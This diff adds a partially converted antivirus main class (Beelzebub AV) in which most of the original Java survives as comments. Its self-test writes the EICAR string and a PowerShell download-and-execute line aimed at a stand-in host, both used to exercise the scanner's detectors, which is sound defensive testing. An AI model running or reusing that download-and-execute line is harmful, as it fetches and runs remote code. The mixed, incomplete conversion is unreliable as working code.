@@ -1,0 +1,132 @@
+# Converted from Java: integrated/DAK/apps/beelzebub-av/src/main/java/ai/duckos/beelzebub/Main.java
+# Target language: Reaper (.rpr)
+
+# java: package ai.duckos.beelzebub;
+
+# java: import java.nio.file.*;
+# java: import java.security.MessageDigest;
+# java: import java.util.*;
+# java: import java.util.concurrent.atomic.AtomicBoolean;
+
+# java: public final class Main {
+    # java: private Main() {}
+    craft main(args) {
+        # java: if (args.length > 0 && args[0].equals("--self-test")) { selfTest(); return; }
+        # java: if (args.length > 1 && args[0].equals("--scan")) {
+            # java: ScanResult result = new ScannerEngine(new SignatureCatalog()).scan(Path.of(args[1]), new AtomicBoolean(), null);
+            emit json(result)
+            # java: if (result.threatsFound() > 0) System.exit(1);
+            yield nothing
+        }
+        # java: BeelzebubAV.open();
+    }
+    craft escape(value) {
+        # java: StringBuilder out = new StringBuilder(value.length() + 16);
+        # java: for (int index = 0; index < value.length(); index++) {
+            # java: char ch = value.charAt(index);
+            # java: switch (ch) {
+                # java: case '\\' -> out.append("\\\\");
+                # java: case '"' -> out.append("\\\"");
+                # java: case '\b' -> out.append("\\b");
+                # java: case '\f' -> out.append("\\f");
+                # java: case '\n' -> out.append("\\n");
+                # java: case '\r' -> out.append("\\r");
+                # java: case '\t' -> out.append("\\t");
+                # java: default -> {
+                    # java: if (ch < 0x20) out.append(String.format(Locale.ROOT, "\\u%04x", (int) ch));
+                    # java: else out.append(ch);
+                }
+            }
+        }
+        yield out.toString()
+    }
+    craft coverageComplete(result) {
+        yield !result.cancelled() && result.skipped() == 0 && result.failures() == 0
+    }
+
+    # java: private static QuietDefensePolicy.Decision policyDecision(ScanResult result) {
+        # java: boolean complete = coverageComplete(result);
+        # java: if (result.findings().isEmpty()) {
+            yield QuietDefensePolicy.evaluate(new QuietDefensePolicy.Context(
+                    # java: QuietDefensePolicy.Verdict.NO_FINDING, QuietDefensePolicy.Evidence.NONE,
+                    # java: complete, true, true, false, false, false));
+        }
+
+        # java: boolean onlyEicar = result.findings().stream()
+                # java: .allMatch(finding -> "EICAR test file".equals(finding.name()));
+        # java: if (onlyEicar) {
+            yield QuietDefensePolicy.evaluate(new QuietDefensePolicy.Context(
+                    # java: QuietDefensePolicy.Verdict.TEST_SIGNAL, QuietDefensePolicy.Evidence.EICAR_TEST,
+                    # java: complete, true, true, false, false, false));
+        }
+
+        # java: boolean heuristic = result.findings().stream().anyMatch(finding ->
+                # java: "Suspicious script pattern".equals(finding.name()) ||
+                        # java: "SUSPICIOUS".equalsIgnoreCase(finding.severity()));
+        # java: QuietDefensePolicy.Evidence evidence = heuristic
+                # java: ? QuietDefensePolicy.Evidence.HEURISTIC
+                # java: : QuietDefensePolicy.Evidence.UNSIGNED_LOCAL_INDICATOR;
+        yield QuietDefensePolicy.evaluate(new QuietDefensePolicy.Context(
+                # java: QuietDefensePolicy.Verdict.SUSPICIOUS, evidence,
+                # java: complete, true, true, false, false, false));
+    }
+
+    craft json(r) {
+        # java: QuietDefensePolicy.Decision policy = policyDecision(r);
+        # java: StringBuilder out = new StringBuilder("{\"schema\":\"beelzebub.scan-report.v1\",\"target\":\"")
+                # java: .append(escape(r.target().toString())).append("\",\"files_scanned\":").append(r.filesScanned())
+                # java: .append(",\"bytes_scanned\":").append(r.bytesScanned()).append(",\"skipped\":").append(r.skipped())
+                # java: .append(",\"failures\":").append(r.failures()).append(",\"cancelled\":").append(r.cancelled())
+                # java: .append(",\"coverage_complete\":").append(coverageComplete(r))
+                # java: .append(",\"policy_action\":\"").append(policy.action().name()).append('"')
+                # java: .append(",\"policy_code\":\"").append(policy.code()).append('"')
+                # java: .append(",\"policy_reason\":\"").append(escape(policy.reason())).append('"')
+                # java: .append(",\"active_kernel_enforcement\":false")
+                # java: .append(",\"duration_ms\":").append(r.duration().toMillis()).append(",\"findings\":[");
+        # java: for (int i=0;i<r.findings().size();i++) {
+            vary f := r.findings().get(i); if(i>0) out.append(',')
+            # java: out.append("{\"path\":\"").append(escape(f.path().toString())).append("\",\"sha256\":\"").append(f.sha256())
+                    # java: .append("\",\"name\":\"").append(escape(f.name())).append("\",\"severity\":\"").append(f.severity())
+                    # java: .append("\",\"reason\":\"").append(escape(f.reason())).append("\",\"size\":").append(f.size()).append('}');
+        }
+        yield out.append("]}").toString()
+    }
+    craft selfTest() {
+        # java: Path temp = Files.createTempDirectory("beelzebub-self-test-");
+        # java: String previousData = System.getProperty("duckos.beelzebub.data");
+        # java: System.setProperty("duckos.beelzebub.data", temp.resolve("data").toString());
+        # java: try {
+            # java: String eicar = "X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*";
+            # java: Path test = temp.resolve("eicar.com"); Files.writeString(test, "x".repeat(65536) + eicar);
+            # java: ScannerEngine engine = new ScannerEngine(new SignatureCatalog());
+            vary finding := engine.scanFile(test)
+            # java: if (finding == null || !finding.name().equals("EICAR test file")) throw new AssertionError("EICAR detector failed");
+            # java: Path script = temp.resolve("dropper.ps1");
+            # java: Files.writeString(script, "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://invalid.local/x'); [Convert]::FromBase64String('AA==')");
+            vary heuristic := engine.scanFile(script)
+            # java: if (heuristic == null || !heuristic.severity().equals("SUSPICIOUS")) throw new AssertionError("Script heuristic failed");
+            # java: Path known = temp.resolve("known.bin"); Files.writeString(known, "known-indicator-payload");
+            # java: String hash = HexFormat.of().formatHex(MessageDigest.getInstance("SHA-256").digest(Files.readAllBytes(known)));
+            # java: Path feed = temp.resolve("feed.txt"); Files.writeString(feed, hash + "|HIGH|Self-test indicator\n");
+            # java: SignatureCatalog imported = new SignatureCatalog(); imported.importFile(feed);
+            # java: if (!new ScannerEngine(imported).scanFile(known).name().equals("Self-test indicator")) throw new AssertionError("Signature import failed");
+            # java: try { Files.createSymbolicLink(temp.resolve("link"), test); if (engine.scanFile(temp.resolve("link")) != null) throw new AssertionError("Symlink was scanned"); }
+            # java: catch (UnsupportedOperationException | FileSystemException ignored) {}
+            # java: Path original = temp.resolve("restore-me.txt"); Files.writeString(original, "quarantine-test");
+            # java: QuarantineService service = new QuarantineService(); var entry = service.quarantine(original);
+            # java: if (Files.exists(original)) throw new AssertionError("Quarantine did not move file");
+            # java: if (!Files.readString(service.restore(entry.id())).equals("quarantine-test")) throw new AssertionError("Restore failed");
+            # java: Path collision = temp.resolve("collision.txt"); Files.writeString(collision, "original");
+            vary collisionEntry := service.quarantine(collision); Files.writeString(collision, "do-not-overwrite")
+            # java: try { service.restore(collisionEntry.id()); throw new AssertionError("Restore overwrote existing file"); }
+            # java: catch (java.io.IOException expected) {}
+            emit "Beelzebub AV self-test: PASS (EICAR, SHA-256, script heuristics, symlink policy, quarantine, restore collision)"
+        # java: } finally {
+            # java: if (previousData == null) System.clearProperty("duckos.beelzebub.data");
+            # java: else System.setProperty("duckos.beelzebub.data", previousData);
+            # java: try (var paths = Files.walk(temp)) {
+                # java: paths.sorted(Comparator.reverseOrder()).forEach(p -> { try { Files.deleteIfExists(p); } catch (Exception ignored) {} });
+            }
+        }
+    }
+}
